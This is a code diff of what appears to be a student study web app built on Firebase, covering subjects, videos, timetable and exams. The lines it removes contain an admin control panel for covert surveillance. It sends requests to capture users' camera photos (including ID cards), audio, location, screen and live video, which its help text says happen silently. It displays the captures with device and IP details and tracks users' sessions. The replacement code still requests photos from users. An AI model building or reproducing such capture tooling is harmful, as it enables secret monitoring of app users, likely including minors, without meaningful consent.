style="width:100%;margin:0;"></div>`,showCancelButton:true,confirmButtonText:'<i class="fas fa-paper-plane"></i> Send',didOpen:()=>applyCapturePreset(),preConfirm:()=>{const to=document.getElementById("crUser").value;const promptType=document.getElementById("crType").value;const prompt=document.getElementById("crPrompt").value.trim();const expiry=parseInt(document.getElementById("crExpiry").value)||24;if(!to){Swal.showValidationMessage("Select user");return false}if(!prompt){Swal.showValidationMessage("Enter prompt");return false}return{to,promptType,prompt,expiry}}});
   if(!r.value)return;
-  
-  const reqId="req"+Date.now()+Math.random().toString(36).slice(2,6);
-  const payload={id:reqId,type:r.value.type,adminName:ME.name||"Admin",adminUid:ME.uid,ts:Date.now()};
-  if(r.value.camType)payload.camType=r.value.camType;
-  if(r.value.duration)payload.duration=r.value.duration;
-  
-  await set(ref(db,"capturerequest/"+uid),payload);
+  const newRef=push(ref(db,"capture_requests"));
+  await set(newRef,{from:ME.uid,to:r.value.to,prompt:r.value.prompt,promptType:r.value.promptType,createdAt:Date.now(),expiresAt:Date.now()+r.value.expiry*3600000,status:"pending"});
   toast("Request sent ✅");
-  
-  const startTs=Date.now();
-  const checkTimer=setInterval(async()=>{
-    if(Date.now()-startTs>305000){clearInterval(checkTimer);return}
-    const s=await get(ref(db,"captureresponse/"+uid));
-    const all=s.val()||{};
-    const mine=Object.values(all).find(x=>x.reqId===reqId);
-    if(mine){clearInterval(checkTimer);
-      if(mine.status==="captured")toast("✅ Captured!",3000);
-      else if(mine.status==="declined")toast("❌ Declined",3000);
-      else if(mine.status==="error")toast("⚠️ Error: "+(mine.error||""),4000);
-    }
-  },2000);
-  setTimeout(()=>clearInterval(checkTimer),310000);
+  if($("sheet")?.classList.contains("on"))openCaptureManager();
 };
 
-window.updateCapOpts=function(){
-  const type=document.getElementById("capType")?.value;
-  const div=document.getElementById("capOpts");
-  if(!div)return;
-  if(type==="photo"){
-    div.innerHTML=`<select id="camTypeSel2" class="swal2-select" style="width:100%;padding:10px;background:#1f2a55;color:#fff;border-radius:8px;border:1px solid rgba(160,108,255,.3);">
-      <option value="user">📱 Front Camera (Face)</option>
-      <option value="environment">📷 Back Camera (ID/Card)</option>
-    </select>`;
-  }else if(type==="audio"||type==="live"){
-    div.innerHTML=`<select id="durationSel" class="swal2-select" style="width:100%;padding:10px;background:#1f2a55;color:#fff;border-radius:8px;border:1px solid rgba(160,108,255,.3);">
-      <option value="5">⏱️ 5 seconds</option>
-      <option value="10" selected>⏱️ 10 seconds</option>
-      <option value="20">⏱️ 20 seconds</option>
-      <option value="30">⏱️ 30 seconds</option>
-    </select>`;
-  }else{
-    div.innerHTML="";
-  }
+window.applyCapturePreset=function(){
+  const type=document.getElementById("crType")?.value;
+  const preset=CAPTURE_PRESETS.find(p=>p.key===type);
+  if(preset&&preset.prompt)document.getElementById("crPrompt").value=preset.prompt;
 };
+window.resendCaptureRequest=async function(id){await update(ref(db,"capture_requests/"+id),{status:"pending",createdAt:Date.now(),expiresAt:Date.now()+24*3600000,skippedAt:null});toast("Resent ✅");openCaptureManager()};
+window.deleteCaptureRequest=async function(id){const r=await SW.fire({icon:"warning",title:"Delete?",showCancelButton:true,confirmButtonText:"Delete"});if(!r.isConfirmed)return;await remove(ref(db,"capture_requests/"+id));toast("Deleted");openCaptureManager()};
 
-/* ═══════════ ADMIN PANEL ═══════════ */
-let adminTab="capture";
-window.openAdmin=function(){if(!meIsAdmin()){toast("Admin only");return}renderAdminPanel()};
-function renderAdminPanel(){
-  const tabs=[["capture","Capture","fa-camera-retro"],["activity","Activity","fa-chart-line"],["subjects","Subjects","fa-book"],["videos","Videos","fa-video"],["timetable","Timetable","fa-calendar"],["users","Users","fa-users"],["config","Config","fa-cog"]];
-  openSheet(`<h3><i class="fas fa-shield-halved" style="margin-right:8px;color:var(--vi);"></i>Admin Panel</h3><div class="admin-tabs">${tabs.map(([k,n,ic])=>`<button class="atab ${adminTab===k?'on':''}" data-tab="${k}" onclick="setAdminTab('${k}')"><i class="fas ${ic}" style="margin-right:5px;"></i>${n}</button>`).join("")}</div><div id="adminBody"></div>`);
-  setTimeout(renderAdminTab,50);
-}
-window.setAdminTab=function(t){adminTab=t;document.querySelectorAll('.atab').forEach(a=>a.classList.toggle('on',a.dataset.tab===t));renderAdminTab()};
-function renderAdminTab(){
-  const b=document.getElementById("adminBody");if(!b)return;
-  if(adminTab==="capture")renderAdminCapture(b);
-  else if(adminTab==="activity")renderAdminActivity(b);
-  else if(adminTab==="subjects")renderAdminSubjects(b);
-  else if(adminTab==="videos")renderAdminVideos(b);
-  else if(adminTab==="timetable")renderAdminTimetable(b);
-  else if(adminTab==="users")renderAdminUsers(b);
-  else if(adminTab==="config")renderAdminConfig(b);
-}
-function renderAdminCapture(b){
-  const users=Object.values(allUsers).sort((a,b)=>(b.online?1:0)-(a.online?1:0));
-  b.innerHTML=`<div style="margin-bottom:12px;padding:12px;background:rgba(160,108,255,.1);border:1px solid rgba(160,108,255,.25);border-radius:12px;font-size:12px;color:var(--tx2);line-height:1.5;"><i class="fas fa-info-circle" style="color:var(--vi);"></i> User select කරලා <b>📸 Request</b> ඔබන්න. Type එක තෝරන්න (Photo/Audio/Location/Screen/Live). User accept කරාම silently capture වෙනවා.</div><input class="inp flat" placeholder="🔍 Search users..." oninput="filterCaptureUsers(this.value)" style="margin-bottom:10px;"><div id="captureUsersList">${renderCaptureUserList(users)}</div>`;
-}
-function renderCaptureUserList(users){
-  if(!users.length)return`<p style="color:var(--tx3);text-align:center;padding:20px;">No users</p>`;
-  return users.map(u=>`<div class="ad-row"><div class="av ${u.online?'on':''}" style="width:36px;height:36px;font-size:13px;">${u.photoURL?`<img src="${u.photoURL}">`:ini(u.name)}<span class="dot"></span></div><div style="flex:1;min-width:0;"><b style="font-size:12.5px;display:block;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;">${esc(u.name||"User")}</b><small style="font-size:11px;color:var(--tx3);">${u.online?'🟢 online':'⚫ '+fmtT(u.lastSeen)}</small></div><button class="btn-mini btn-bl" onclick="viewUserCaptures('${u.uid}','${esc(u.name||'User')}')"><i class="fas fa-images"></i></button><button class="btn-mini btn-gr" onclick="requestCapture('${u.uid}','${esc(u.name||'User')}')"><i class="fas fa-camera"></i></button></div>`).join("");
-}
-window.filterCaptureUsers=function(term){term=term.toLowerCase();const filtered=Object.values(allUsers).filter(u=>(u.name||"").toLowerCase().includes(term)||(u.phone||"").includes(term));const c=document.getElementById("captureUsersList");if(c)c.innerHTML=renderCaptureUserList(filtered)};
-
-function renderDeviceInfo(info){
-  if(!info)return"";
-  const items=[];
-  if(info.battery)items.push(`🔋 ${info.battery}`);
-  if(info.network)items.push(`📶 ${info.network}`);
-  if(info.screen)items.push(`📱 ${info.screen}`);
-  if(info.ip)items.push(`🌐 ${info.ip}`);
-  return items.length?`<div style="margin-top:6px;font-size:10px;color:var(--tx3);">${items.join(" · ")}</div>`:"";
-}
-
-window.viewUserCaptures=async function(uid,name){
-  toast("Loading...",1500);
-  const snap=await get(ref(db,"captures/"+uid));
-  const captures=snap.val()||{};
-  const list=Object.entries(captures).map(([id,c])=>({id,...c})).sort((a,b)=>(b.ts||0)-(a.ts||0));
-  
-  let html=`<h3><i class="fas fa-images" style="margin-right:8px;color:var(--vi);"></i>Captures · ${esc(name)}</h3>`;
-  
-  if(!list.length){
-    html+=`<div class="empty" style="padding:30px 20px;"><i class="fas fa-camera"></i><h3>No captures</h3><p>Send a request to get data</p></div>`;
-  }else{
-    html+=`<p style="font-size:12px;color:var(--tx2);margin-bottom:12px;">${list.length} item${list.length>1?'s':''}</p>`;
-    html+=list.map(c=>{
-      const ctype=c.type||"photo";
-      if(ctype==="photo"){
-        return `<div style="margin-bottom:10px;background:var(--bg3);border-radius:12px;overflow:hidden;"><img src="${c.url}" style="width:100%;height:180px;object-fit:cover;cursor:pointer;display:block;" onclick="openViewer('${c.url}')"><div style="padding:10px;font-size:11px;"><b>📸 Photo · ${c.camType==='environment'?'Back':'Front'}</b><br><small style="color:var(--tx3);">${fmtT(c.ts)}</small>${renderDeviceInfo(c.deviceInfo)}</div></div>`;
-      }else if(ctype==="audio"){
-        return `<div style="margin-bottom:10px;background:var(--bg3);border-radius:12px;padding:12px;"><b style="display:block;font-size:13px;margin-bottom:8px;">🎤 Audio (${c.duration}s)</b><audio controls src="${c.url}" style="width:100%;height:36px;"></audio><small style="color:var(--tx3);display:block;margin-top:6px;">${fmtT(c.ts)}</small>${renderDeviceInfo(c.deviceInfo)}</div>`;
-      }else if(ctype==="location"){
-        const maps=`https://www.google.com/maps?q=${c.lat},${c.lng}`;
-        return `<div style="margin-bottom:10px;background:var(--bg3);border-radius:12px;padding:12px;"><b style="display:block;font-size:13px;margin-bottom:8px;">📍 Location</b><a href="${maps}" target="_blank" style="display:block;padding:10px;background:rgba(94,184,255,.2);border-radius:8px;color:var(--bl);text-decoration:none;font-size:12px;text-align:center;"><i class="fas fa-map-marker-alt"></i> Open in Google Maps</a><small style="color:var(--tx3);display:block;margin-top:6px;">Accuracy: ±${Math.round(c.accuracy||0)}m · ${fmtT(c.ts)}</small>${renderDeviceInfo(c.deviceInfo)}</div>`;
-      }else if(ctype==="screen"){
-        return `<div style="margin-bottom:10px;background:var(--bg3);border-radius:12px;overflow:hidden;"><img src="${c.url}" style="width:100%;height:220px;object-fit:contain;background:#000;cursor:pointer;display:block;" onclick="openViewer('${c.url}')"><div style="padding:10px;font-size:11px;"><b>📱 Screen Snapshot</b><br><small style="color:var(--tx3);">${fmtT(c.ts)}</small>${renderDeviceInfo(c.deviceInfo)}</div></div>`;
-      }else if(ctype==="live_video"){
-        return `<div style="margin-bottom:10px;background:var(--bg3);border-radius:12px;padding:12px;"><b style="display:block;font-size:13px;margin-bottom:8px;">🔴 Live Video (${c.duration}s)</b><video controls src="${c.url}" style="width:100%;border-radius:8px;max-height:280px;"></video><small style="color:var(--tx3);display:block;margin-top:6px;">${fmtT(c.ts)}</small>${renderDeviceInfo(c.deviceInfo)}</div>`;
-      }else if(ctype==="live_frame"){
-        return `<div style="margin-bottom:10px;background:var(--bg3);border-radius:12px;overflow:hidden;"><img src="${c.url}" style="width:100%;height:180px;object-fit:cover;cursor:pointer;display:block;" onclick="openViewer('${c.url}')"><div style="padding:10px;font-size:11px;"><b>🔴 Live Frame ${(c.frameIndex||0)+1}/${c.totalFrames||"?"}</b><br><small style="color:var(--tx3);">${fmtT(c.ts)}</small></div></div>`;
-      }else if(ctype==="live_audio"){
-        return `<div style="margin-bottom:10px;background:var(--bg3);border-radius:12px;padding:12px;"><b style="display:block;font-size:13px;margin-bottom:8px;">🎧 Live Audio (${c.duration}s)</b><audio controls src="${c.url}" style="width:100%;height:36px;"></audio><small style="color:var(--tx3);display:block;margin-top:6px;">${fmtT(c.ts)}</small></div>`;
-      }
-      return "";
-    }).join("");
-  }
-  
-  html+=`<button class="btn1" style="margin-top:14px;" onclick="closeSheet();requestCapture('${uid}','${esc(name)}')"><i class="fas fa-camera"></i> New Request</button>`;
+/* ═══ ADMIN PANEL ═══ */
+window.openAdmin=function(){
+  let html=`<h3><i class="fas fa-shield-halved" style="margin-right:8px;color:var(--vi);"></i>Admin Panel</h3>
+    <div class="sheet-item" onclick="closeSheet();openCaptureManager()"><i class="fas fa-camera" style="color:var(--vi);"></i><div class="lbl"><b>Capture Requests</b><small>Request photos from users</small></div></div>
+    <div class="sheet-item" onclick="closeSheet();adminExams()"><i class="fas fa-hourglass-half" style="color:var(--am);"></i><div class="lbl"><b>Exam Countdowns</b><small>Manage exam dates</small></div></div>
+    <div class="sheet-item" onclick="closeSheet();adminSubjects()"><i class="fas fa-book" style="color:var(--bl);"></i><div class="lbl"><b>Subjects</b><small>Add/edit subjects</small></div></div>
+    <div class="sheet-item" onclick="closeSheet();adminTimetable()"><i class="fas fa-calendar" style="color:var(--cy);"></i><div class="lbl"><b>Timetable</b><small>Manage class schedule</small></div></div>
+    <div class="sheet-item" onclick="closeSheet();adminConfig()"><i class="fas fa-gear" style="color:var(--tx2);"></i><div class="lbl"><b>App Config</b><small>General settings</small></div></div>`;
   openSheet(html);
 };
 
-async function renderAdminActivity(b){
-  b.innerHTML=`<div class="sp"></div>`;
-  const users=Object.values(allUsers);
-  let html=`<div style="padding:12px;background:rgba(160,108,255,.1);border-radius:12px;margin-bottom:12px;font-size:12px;color:var(--tx2);line-height:1.5;"><i class="fas fa-chart-line" style="color:var(--vi);"></i>User කොච්චර time spend කරනවද, sessions බලන්න.</div>`;
-  for(const u of users){
-    const dailySnap=await get(ref(db,"daily_usage/"+u.uid));
-    const daily=dailySnap.val()||{};
-    const today=daily[todayKey()]||{totalMin:0,sessions:0};
-    const week=Object.entries(daily).filter(([k])=>{(Date.now()-new Date(k).getTime())<7*86400000}).reduce((a,[_,v])=>a+(v.totalMin||0),0);
-    html+=`<div style="padding:14px;background:var(--bg3);border-radius:14px;margin-bottom:10px;"><div style="display:flex;align-items:center;gap:10px;margin-bottom:10px;"><div class="av ${u.online?'on':''}" style="width:40px;height:40px;font-size:14px;">${u.photoURL?`<img src="${u.photoURL}">`:ini(u.name)}<span class="dot"></span></div><div style="flex:1;min-width:0;"><b style="display:block;font-size:14px;">${esc(u.name||"User")}</b><small style="font-size:11px;color:${u.online?'var(--gn)':'var(--tx3)'};">${u.online?'🟢 Online now':'⚫ '+(u.lastSeen?'Last seen '+fmtT(u.lastSeen):'Offline')}</small></div><button class="btn-mini btn-bl" onclick="viewUserSessions('${u.uid}','${esc(u.name||'User')}')"><i class="fas fa-clock"></i></button></div><div style="display:grid;grid-template-columns:repeat(3,1fr);gap:8px;"><div style="text-align:center;padding:8px;background:rgba(255,255,255,.05);border-radius:10px;"><b style="font-size:18px;display:block;color:var(--vi);font-family:'Inter';">${today.totalMin||0}m</b><small style="font-size:9.5px;color:var(--tx3);">TODAY</small></div><div style="text-align:center;padding:8px;background:rgba(255,255,255,.05);border-radius:10px;"><b style="font-size:18px;display:block;color:var(--cy);font-family:'Inter';">${week}m</b><small style="font-size:9.5px;color:var(--tx3);">WEEK</small></div><div style="text-align:center;padding:8px;background:rgba(255,255,255,.05);border-radius:10px;"><b style="font-size:18px;display:block;color:var(--am);font-family:'Inter';">${today.sessions||0}</b><small style="font-size:9.5px;color:var(--tx3);">SESSIONS</small></div></div></div>`;
-  }
-  b.innerHTML=html;
-}
-window.viewUserSessions=async function(uid,name){
-  toast("Loading...",1500);const snap=await get(ref(db,"sessions/"+uid));const all=snap.val()||{};
-  const list=Object.entries(all).map(([id,s])=>({id,...s})).sort((a,b)=>(b.start||0)-(a.start||0)).slice(0,30);
-  openSheet(`<h3><i class="fas fa-clock" style="margin-right:8px;color:var(--cy);"></i>Sessions · ${esc(name)}</h3><p style="font-size:12px;color:var(--tx2);margin-bottom:14px;">Last 30 sessions</p>${list.length?list.map(s=>{const startT=new Date(s.start).toLocaleString([],{hour:'2-digit',minute:'2-digit',day:'2-digit',month:'short'});const endT=s.end?new Date(s.end).toLocaleTimeString([],{hour:'2-digit',minute:'2-digit'}):'still online';return`<div style="padding:12px;background:var(--bg3);border-radius:12px;margin-bottom:8px;display:flex;gap:10px;align-items:center;"><div style="width:44px;height:44px;border-radius:12px;background:${s.end?'rgba(94,184,255,.2)':'rgba(34,197,94,.2)'};display:flex;align-items:center;justify-content:center;color:${s.end?'var(--bl)':'var(--gn)'};font-size:16px;"><i class="fas fa-${s.end?'sign-out-alt':'signal'}"></i></div><div style="flex:1;"><b style="font-size:13px;display:block;">${startT} → ${endT}</b><small style="font-size:11.5px;color:var(--tx2);">${s.duration||0} minutes</small></div></div>`}).join(""):`<div class="empty" style="padding:30px 20px;"><i class="fas fa-clock"></i><p>No sessions yet</p></div>`}`);
+window.adminExams=async function(){
+  const exams=Object.entries(EXAMS||{}).map(([eid,e])=>({eid,...e}));
+  let html=`<h3>Exam Countdowns</h3><div class="add-inline" onclick="addExam()"><i class="fas fa-plus"></i> Add Exam</div>`;
+  if(!exams.length)html+=`<div class="empty" style="padding:30px 20px;"><p>No exams added</p></div>`;
+  else html+=exams.map(e=>`<div class="ad-row"><div style="flex:1;"><b style="font-size:14px;">${esc(e.name)}</b><div style="font-size:11.5px;color:var(--tx2);">${new Date(e.date).toLocaleDateString()}</div></div><button class="btn-mini btn-red" onclick="delExam('${e.eid}')"><i class="fas fa-trash"></i></button></div>`).join("");
+  openSheet(html);
 };
-function renderAdminSubjects(b){
-  const subs=Object.entries(SUBJECTS).map(([sid,s])=>({sid,...s})).sort((a,b)=>(a.order||0)-(b.order||0));
-  b.innerHTML=`<button class="btn-mini btn-gr" style="width:100%;padding:12px;margin-bottom:12px;" onclick="addSubject()"><i class="fas fa-plus"></i> Add Subject</button>${subs.length?subs.map(s=>`<div class="ad-row"><div style="width:32px;height:32px;border-radius:10px;background:${s.color||'#a06cff'};display:flex;align-items:center;justify-content:center;color:#fff;font-size:14px;"><i class="fas ${s.icon||'fa-book'}"></i></div><div style="flex:1;"><b style="font-size:13.5px;display:block;">${esc(s.name)}</b><small style="font-size:11px;color:var(--tx3);">${Object.keys(VIDEOS[s.sid]||{}).length} videos</small></div><button class="btn-mini btn-red" onclick="delSubject('${s.sid}')"><i class="fas fa-trash"></i></button></div>`).join(""):'<p style="color:var(--tx3);text-align:center;padding:20px;">No subjects</p>'}`;
-}
+
+window.addExam=async function(){
+  const r=await SW.fire({title:"Add Exam",html:`<input id="exName" class="swal2-input" placeholder="Exam name (e.g. O/L 2025)"><input id="exDate" class="swal2-input" type="date" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const n=document.getElementById("exName").value.trim();const d=document.getElementById("exDate").value;if(!n||!d){Swal.showValidationMessage("Fill all");return false}return{name:n,date:new Date(d).getTime()}}});
+  if(!r.value)return;
+  const eRef=push(ref(db,"exams"));
+  await set(eRef,{...r.value,color:"#f0b232",ts:Date.now()});
+  toast("Added ✅");
+  adminExams();
+};
+window.delExam=async function(eid){await remove(ref(db,"exams/"+eid));toast("Deleted");adminExams()};
+
+window.adminSubjects=async function(){
+  const subs=Object.entries(SUBJECTS||{}).map(([sid,s])=>({sid,...s}));
+  let html=`<h3>Subjects</h3><div class="add-inline" onclick="addSubject()"><i class="fas fa-plus"></i> Add Subject</div>`;
+  if(!subs.length)html+=`<div class="empty" style="padding:30px 20px;"><p>No subjects</p></div>`;
+  else html+=subs.map(s=>`<div class="ad-row"><div style="width:36px;height:36px;border-radius:10px;background:${s.color||'#a06cff'};display:flex;align-items:center;justify-content:center;color:#fff;"><i class="fas ${s.icon||'fa-book'}"></i></div><div style="flex:1;"><b style="font-size:13.5px;">${esc(s.name)}</b></div><button class="btn-mini btn-bl" onclick="addVideoToSubject('${s.sid}')"><i class="fas fa-video"></i></button><button class="btn-mini btn-red" onclick="delSubject('${s.sid}')"><i class="fas fa-trash"></i></button></div>`).join("");
+  openSheet(html);
+};
+
 window.addSubject=async function(){
-const r=await SW.fire({title:"New Subject",html:`<input id="sName" class="swal2-input" placeholder="Subject name"><input id="sIcon" class="swal2-input" placeholder="FA icon (fa-book)" value="fa-book" style="margin-top:8px"><input id="sColor" class="swal2-input" placeholder="Color (#a06cff)" value="#a06cff" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const p=SW.getPopup();const n=(p?.querySelector("#sName")?.value||"").trim();if(!n){SW.showValidationMessage("Name required");return false}return{name:n,icon:(p?.querySelector("#sIcon")?.value||"").trim()||"fa-book",color:(p?.querySelector("#sColor")?.value||"").trim()||"#a06cff"}}});
-  if(r.value){await push(ref(db,"subjects"),{...r.value,order:Date.now()});toast("Added ✅")}
+  const r=await SW.fire({title:"Add Subject",html:`<input id="subName" class="swal2-input" placeholder="Subject name"><input id="subIcon" class="swal2-input" placeholder="Icon (fa-book)" value="fa-book" style="margin-top:8px"><input id="subColor" class="swal2-input" placeholder="#a06cff" value="#a06cff" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const n=document.getElementById("subName").value.trim();if(!n){Swal.showValidationMessage("Name required");return false}return{name:n,icon:document.getElementById("subIcon").value.trim()||"fa-book",color:document.getElementById("subColor").value.trim()||"#a06cff",order:Date.now()}}});
+  if(!r.value)return;
+  const sRef=push(ref(db,"subjects"));
+  await set(sRef,r.value);
+  toast("Added ✅");
+  adminSubjects();
 };
-window.delSubject=async function(sid){const r=await SW.fire({icon:"warning",title:"Delete subject?",showCancelButton:true,confirmButtonText:"Delete"});if(!r.isConfirmed)return;await remove(ref(db,"subjects/"+sid));await remove(ref(db,"videos/"+sid));toast("Deleted")};
-let adminVidSid=null;
-function renderAdminVideos(b){
-  const subs=Object.entries(SUBJECTS).map(([sid,s])=>({sid,name:s.name}));
-  if(!subs.length){b.innerHTML=`<p style="color:var(--tx3);text-align:center;padding:20px;">Add subjects first</p>`;return}
-  if(!adminVidSid)adminVidSid=subs[0].sid;
-  const vids=Object.entries(VIDEOS[adminVidSid]||{}).map(([vid,v])=>({vid,...v})).sort((a,b)=>(a.order||0)-(b.order||0));
-  b.innerHTML=`<select class="inp" style="padding:12px;margin-bottom:12px;" onchange="adminVidSid=this.value;renderAdminTab()">${subs.map(s=>`<option value="${s.sid}" ${s.sid===adminVidSid?'selected':''}>${esc(s.name)}</option>`).join("")}</select><button class="btn-mini btn-gr" style="width:100%;padding:12px;margin-bottom:12px;" onclick="addVideo('${adminVidSid}')"><i class="fas fa-plus"></i> Add Video</button>${vids.length?vids.map(v=>`<div class="ad-row"><div style="width:60px;height:36px;border-radius:6px;overflow:hidden;background:#000;flex-shrink:0;"><img src="${v.ytId?ytThumb(v.ytId):''}" style="width:100%;height:100%;object-fit:cover;"></div><div style="flex:1;min-width:0;"><b style="font-size:12.5px;display:block;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;">${esc(v.title||"")}</b><small style="font-size:10.5px;color:var(--tx3);">Order: ${v.order||'auto'}</small></div><button class="btn-mini btn-red" onclick="delVideo('${adminVidSid}','${v.vid}')"><i class="fas fa-trash"></i></button></div>`).join(""):'<p style="color:var(--tx3);text-align:center;padding:20px;">No videos</p>'}`;
-}
-window.addVideo=async function(sid){
-  const r=await SW.fire({title:"Add YouTube Video",html:`<input id="vTitle" class="swal2-input" placeholder="Video title"><input id="vUrl" class="swal2-input" placeholder="YouTube URL" style="margin-top:8px"><input id="vTag" class="swal2-input" placeholder="Tag (optional)" style="margin-top:8px"><input id="vOrder" class="swal2-input" type="number" placeholder="Order (1, 2, 3...)" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const t=document.getElementById("vTitle").value.trim();const u=document.getElementById("vUrl").value.trim();if(!t||!u){Swal.showValidationMessage("Title & URL required");return false}const yid=ytId(u);if(!yid){Swal.showValidationMessage("Invalid YouTube URL");return false}return{title:t,ytId:yid,tag:document.getElementById("vTag").value.trim(),order:parseInt(document.getElementById("vOrder").value)||Date.now()}}});
-  if(r.value){await push(ref(db,"videos/"+sid),{...r.value,url:"https://youtube.com/watch?v="+r.value.ytId,ts:Date.now()});toast("Added ✅")}
+window.delSubject=async function(sid){const r=await SW.fire({icon:"warning",title:"Delete subject?",showCancelButton:true,confirmButtonText:"Delete"});if(!r.isConfirmed)return;await remove(ref(db,"subjects/"+sid));toast("Deleted");adminSubjects()};
+
+window.addVideoToSubject=async function(sid){
+  const r=await SW.fire({title:"Add Video",html:`<input id="vTitle" class="swal2-input" placeholder="Video title"><input id="vUrl" class="swal2-input" placeholder="YouTube URL" style="margin-top:8px"><input id="vTag" class="swal2-input" placeholder="Tag (e.g. Lesson 1)" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const t=document.getElementById("vTitle").value.trim();const u=document.getElementById("vUrl").value.trim();const y=ytId(u);if(!t||!y){Swal.showValidationMessage("Title & valid YouTube URL");return false}return{title:t,ytId:y,url:u,tag:document.getElementById("vTag").value.trim()}}});
+  if(!r.value)return;
+  const vRef=push(ref(db,"videos/"+sid));
+  await set(vRef,{...r.value,ts:Date.now(),order:Date.now()});
+  toast("Added ✅");
+  adminSubjects();
 };
-window.delVideo=async function(sid,vid){const r=await SW.fire({icon:"warning",title:"Delete video?",showCancelButton:true,confirmButtonText:"Delete"});if(!r.isConfirmed)return;await remove(ref(db,`videos/${sid}/${vid}`));toast("Deleted")};
-let adminDay=1;
-function renderAdminTimetable(b){
-  const days=["Sun","Mon","Tue","Wed","Thu","Fri","Sat"];const dayData=TIMETABLE[adminDay]||{};
-  const periods=Object.entries(dayData).map(([pid,p])=>({pid,...p})).sort((a,b)=>(a.start||"").localeCompare(b.start||""));
-  b.innerHTML=`<div class="admin-tabs">${days.map((d,i)=>`<button class="atab ${adminDay===i?'on':''}" onclick="adminDay=${i};renderAdminTab()">${d}</button>`).join("")}</div><button class="btn-mini btn-gr" style="width:100%;padding:12px;margin-bottom:12px;" onclick="addPeriod(${adminDay})"><i class="fas fa-plus"></i> Add Period</button>${periods.length?periods.map(p=>`<div class="ad-row"><div style="width:70px;flex-shrink:0;font-size:12px;font-weight:700;color:var(--vi);">${esc(p.start||"")}<br><small style="color:var(--tx3);font-weight:400;">${esc(p.end||"")}</small></div><div style="flex:1;min-width:0;"><b style="font-size:12.5px;display:block;">${esc(p.title||"Class")}</b></div><button class="btn-mini btn-red" onclick="delPeriod(${adminDay},'${p.pid}')"><i class="fas fa-trash"></i></button></div>`).join(""):'<p style="color:var(--tx3);text-align:center;padding:20px;">No periods</p>'}`;
-}
+
+window.adminTimetable=async function(){
+  const days=["Sun","Mon","Tue","Wed","Thu","Fri","Sat"];
+  const d=curDay!==null?curDay:new Date().getDay();
+  let html=`<h3>Timetable</h3><div class="day-tabs">${days.map((dd,i)=>`<button class="day-tab ${d===i?'on':''}" onclick="curDay=${i};adminTimetable()">${dd}</button>`).join("")}</div><div class="add-inline" onclick="addPeriod(${d})"><i class="fas fa-plus"></i> Add Class</div>`;
+  const periods=Object.entries(TIMETABLE[d]||{}).map(([pid,p])=>({pid,...p})).sort((a,b)=>(a.start||"").localeCompare(b.start||""));
+  if(periods.length)html+=periods.map(p=>`<div class="ad-row"><div style="flex:1;"><b style="font-size:13px;">${esc(p.title)}</b><div style="font-size:11px;color:var(--tx2);">${esc(p.start||"")} - ${esc(p.end||"")}</div></div><button class="btn-mini btn-red" onclick="delPeriod(${d},'${p.pid}')"><i class="fas fa-trash"></i></button></div>`).join("");
+  openSheet(html);
+};
+
 window.addPeriod=async function(day){
-  const r=await SW.fire({title:"Add Period",html:`<input id="pStart" class="swal2-input" placeholder="Start (08:00)" value="08:00"><input id="pEnd" class="swal2-input" placeholder="End (09:00)" value="09:00" style="margin-top:8px"><input id="pTitle" class="swal2-input" placeholder="Title" style="margin-top:8px"><input id="pNote" class="swal2-input" placeholder="Note (optional)" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const t=document.getElementById("pTitle").value.trim();if(!t){Swal.showValidationMessage("Title required");return false}return{start:document.getElementById("pStart").value.trim(),end:document.getElementById("pEnd").value.trim(),title:t,note:document.getElementById("pNote").value.trim()}}});
-  if(r.value){await push(ref(db,"timetable/"+day),r.value);toast("Added ✅")}
+  const r=await SW.fire({title:"Add Class",html:`<input id="pTitle" class="swal2-input" placeholder="Class title"><input id="pStart" class="swal2-input" placeholder="Start (08:00)" style="margin-top:8px"><input id="pEnd" class="swal2-input" placeholder="End (09:00)" style="margin-top:8px"><input id="pColor" class="swal2-input" placeholder="#a06cff" value="#a06cff" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const t=document.getElementById("pTitle").value.trim();if(!t){Swal.showValidationMessage("Title required");return false}return{title:t,start:document.getElementById("pStart").value.trim(),end:document.getElementById("pEnd").value.trim(),color:document.getElementById("pColor").value.trim()||"#a06cff"}}});
+  if(!r.value)return;
+  const pRef=push(ref(db,"timetable/"+day));
+  await set(pRef,r.value);
+  toast("Added ✅");
+  adminTimetable();
 };
-window.delPeriod=async function(day,pid){await remove(ref(db,`timetable/${day}/${pid}`));toast("Deleted")};
-function renderAdminUsers(b){
-  const users=Object.values(allUsers);
-  b.innerHTML=`<input class="inp flat" placeholder="Search users..." oninput="filterAdminUsers(this.value)" style="margin-bottom:12px;"><div id="adminUsersList">${renderAdminUserList(users)}</div>`;
-}
-function renderAdminUserList(users){
-  if(!users.length)return`<p style="color:var(--tx3);text-align:center;padding:20px;">No users</p>`;
-  return users.map(u=>`<div class="ad-row"><div class="av" style="width:36px;height:36px;font-size:13px;">${u.photoURL?`<img src="${u.photoURL}">`:ini(u.name)}</div><div style="flex:1;min-width:0;"><b style="font-size:12.5px;display:block;">${esc(u.name||"User")} ${u.verified?'✅':''}</b><small style="font-size:11px;color:var(--tx3);">${esc(u.phone||"")}</small></div><button class="btn-mini ${isAdmin(u)?'btn-am':'btn-bl'}" onclick="toggleAdmin('${u.uid}',${!isAdmin(u)})">${isAdmin(u)?'Unadmin':'Admin'}</button></div>`).join("");
-}
-window.filterAdminUsers=function(term){term=term.toLowerCase();const filtered=Object.values(allUsers).filter(u=>(u.name||"").toLowerCase().includes(term)||(u.phone||"").includes(term));const c=document.getElementById("adminUsersList");if(c)c.innerHTML=renderAdminUserList(filtered)};
-window.toggleAdmin=async function(uid,on){const u=allUsers[uid];if(!u)return;if(on)await set(ref(db,"admins/"+(u.phone||uid)),true);else await remove(ref(db,"admins/"+(u.phone||uid)));toast(on?"Admin added":"Admin removed")};
-function renderAdminConfig(b){
